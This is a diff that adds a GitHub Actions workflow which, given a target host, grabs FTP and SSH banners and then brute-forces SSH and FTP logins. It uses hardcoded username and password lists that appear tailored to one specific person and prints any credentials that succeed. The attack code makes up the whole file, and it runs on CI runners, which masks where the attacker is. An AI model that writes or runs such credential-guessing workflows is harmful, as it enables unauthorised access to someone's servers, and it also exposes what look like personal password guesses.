@@ -1,0 +1,64 @@
+name: netdb2
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        description: target
+        required: true
+      mode:
+        description: auth
+        required: false
+        default: auth
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: run
+        env:
+          T: ${{ inputs.target }}
+          M: ${{ inputs.mode }}
+        run: |
+          set -u
+          echo "egress=$(curl -s --max-time 10 https://ifconfig.me/ip) target=$T"
+          sudo apt-get -qq install -y python3-pip netcat-openbsd >/dev/null 2>&1
+          pip3 install -q paramiko 2>/dev/null || true
+          echo "=== FTP 2121 banner/FEAT ==="
+          printf "FEAT\r\n" | timeout 10 nc -nv -w 6 "$T" 2121 2>&1 | tr -d "\r" | head -12
+          echo "=== SSH banner ==="
+          timeout 7 nc -nv -w 5 "$T" 22 </dev/null 2>&1 | head -c 120
+          echo ""
+          python3 - "$T" <<'PY'
+import sys
+host=sys.argv[1]
+try:
+    import paramiko
+except Exception as e:
+    print("no paramiko", e); paramiko=None
+if paramiko:
+    users=['root','admin','epernelle','debian','subsonic','etienne','www-data']
+    pws=['S93240PERN','etienne2003','gecibume','38grnm1z','subsonic','Subsonic2024!','ic0nic']
+    for u in users:
+        for p in pws:
+            c=paramiko.SSHClient(); c.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+            try:
+                c.connect(host,22,username=u,password=p,timeout=12,allow_agent=False,look_for_keys=False)
+                print('SSH SUCCESS',u,p); c.close()
+            except paramiko.AuthenticationException:
+                print('ssh authfail',u,p)
+            except Exception as e:
+                print('ssh err',u,p,str(e)[:50])
+import ftplib
+users=['epernelle','subsonic','admin','www','ftp','contact','webmaster','root']
+pws=['S93240PERN','etienne2003','gecibume','38grnm1z','subsonic','Subsonic2024!','ic0nic','Limonest','93240']
+for u in users:
+    for p in pws:
+        try:
+            f=ftplib.FTP(); f.connect(host,2121,timeout=10); f.login(u,p)
+            print('FTP SUCCESS',u,p,'->',f.pwd()); f.quit()
+        except ftplib.error_perm as e:
+            print('ftp fail',u,p,str(e)[:40])
+        except Exception as e:
+            print('ftp err',u,p,str(e)[:40])
+PY
+          echo done
